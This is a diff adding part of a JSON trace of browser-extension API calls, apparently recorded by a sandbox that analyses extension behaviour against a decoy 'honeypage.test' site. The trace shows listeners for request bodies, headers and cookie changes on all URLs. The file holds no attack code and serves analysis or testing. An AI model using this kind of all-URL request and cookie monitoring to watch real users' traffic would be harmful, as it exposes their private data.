+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 4,
+      "t_wall": 1795774706344
+    },
+    {
+      "ts": 0.014,
+      "api": "browser.webRequest.onBeforeRequest.addListener",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "https://zap/zapCallBackUrl/*"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 5,
+      "t_wall": 1795774706344
+    },
+    {
+      "ts": 0.014,
+      "api": "browser.tabs.onUpdated.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 6,
+      "t_wall": 1795774706344
+    },
+    {
+      "ts": 0.014,
+      "api": "browser.tabs.onCreated.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 7,
+      "t_wall": 1795774706344
+    },
+    {
+      "ts": 0.014,
+      "api": "browser.tabs.onReplaced.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 8,
+      "t_wall": 1795774706344
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.runtime.onStartup.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 9,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.runtime.onInstalled.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 10,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 11,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 12,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 13,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.tabs.onActivated.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 14,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.tabs.onRemoved.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 16,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.tabs.onUpdated.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 15,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.webRequest.onBeforeRequest.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "<all_urls>"
+          ]
+        },
+        {
+          "array_len": 1,
+          "strings": [
+            "requestBody"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 17,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.webRequest.onSendHeaders.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "<all_urls>"
+          ]
+        },
+        {
+          "array_len": 1,
+          "strings": [
+            "requestHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 18,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.webRequest.onBeforeRedirect.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "<all_urls>"
+          ]
+        },
+        {
+          "array_len": 1,
+          "strings": [
+            "responseHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 19,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.015,
+      "api": "browser.webRequest.onCompleted.addListener",
+      "arg_count": 3,
+      "args": [
+        {
+          "keys": [
+            "urls",
+            "types"
+          ],
+          "urls": [
+            "<all_urls>"
+          ]
+        },
+        {
+          "array_len": 1,
+          "strings": [
+            "responseHeaders"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 20,
+      "t_wall": 1795774706345
+    },
+    {
+      "ts": 0.016,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "active",
+            "currentWindow"
+          ],
+          "active": true,
+          "currentWindow": true
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 21,
+      "t_wall": 1795774706346
+    },
+    {
+      "ts": 0.016,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 23,
+      "t_wall": 1795774706346
+    },
+    {
+      "ts": 0.016,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 24,
+      "t_wall": 1795774706346
+    },
+    {
+      "ts": 0.016,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 25,
+      "t_wall": 1795774706346
+    },
+    {
+      "ts": 0.017,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 26,
+      "t_wall": 1795774706347
+    },
+    {
+      "ts": 0.017,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 27,
+      "t_wall": 1795774706347
+    },
+    {
+      "ts": 0.017,
+      "api": "browser.cookies.onChanged.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 28,
+      "t_wall": 1795774706347
+    },
+    {
+      "ts": 0.017,
+      "api": "browser.tabs.onUpdated.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 29,
+      "t_wall": 1795774706347
+    },
+    {
+      "ts": 0.018,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 31,
+      "t_wall": 1795774706348
+    },
+    {
+      "ts": 0.018,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 33,
+      "t_wall": 1795774706348
+    },
+    {
+      "ts": 0.018,
+      "api": "browser.scripting.unregisterContentScripts",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "ids"
+          ]
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 35,
+      "t_wall": 1795774706348
+    },
+    {
+      "ts": 0.018,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 34,
+      "t_wall": 1795774706348
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 36,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.tabs.onCreated.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 38,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 37,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.tabs.onUpdated.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 39,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.webNavigation.onCreatedNavigationTarget.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 41,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.tabs.onRemoved.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 40,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 42,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.019,
+      "api": "browser.alarms.onAlarm.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 43,
+      "t_wall": 1795774706349
+    },
+    {
+      "ts": 0.02,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "active",
+            "lastFocusedWindow"
+          ],
+          "active": true
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 47,
+      "t_wall": 1795774706350
+    },
+    {
+      "ts": 0.02,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 46,
+      "t_wall": 1795774706350
+    },
+    {
+      "ts": 0.02,
+      "api": "browser.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 45,
+      "t_wall": 1795774706350
+    },
+    {
+      "ts": 0.025,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwytw891-e0m2xo",
+      "report_seq": 11,
+      "t_wall": 1795774707422
+    },
+    {
+      "ts": 0.025,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "channel",
+            "type",
+            "url",
+            "reason"
+          ],
+          "url": "http://honeypage.test/harvest"
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwytw891-e0m2xo",
+      "report_seq": 12,
+      "t_wall": 1795774707422
+    },
+    {
+      "ts": 0.025,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwytw891-e0m2xo",
+      "report_seq": 13,
+      "t_wall": 1795774707422
+    },
+    {
+      "ts": 0.025,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwytw891-e0m2xo",
+      "report_seq": 14,
+      "t_wall": 1795774707422
+    },
+    {
+      "ts": 0.035,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "currentWindow"
+          ],
+          "currentWindow": true
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 48,
+      "t_wall": 1795774706365
+    },
+    {
+      "ts": 0.037,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": []
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 51,
+      "t_wall": 1795774706367
+    },
+    {
+      "ts": 0.04,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": []
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 54,
+      "t_wall": 1795774706370
+    },
+    {
+      "ts": 0.054,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": []
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 59,
+      "t_wall": 1795774706384
+    },
+    {
+      "ts": 0.555,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": []
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 60,
+      "t_wall": 1795774706885
+    },
+    {
+      "ts": 1.047,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "channel",
+            "type",
+            "reason",
+            "location",
+            "ts"
+          ]
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwytw891-e0m2xo",
+      "report_seq": 18,
+      "t_wall": 1795774708444
+    },
+    {
+      "ts": 2.06,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": []
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 64,
+      "t_wall": 1795774708390
+    },
+    {
+      "ts": 5.099,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": []
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwytw7fe-1mstvj",
+      "report_seq": 65,
+      "t_wall": 1795774711429
+    }
+  ]
+}
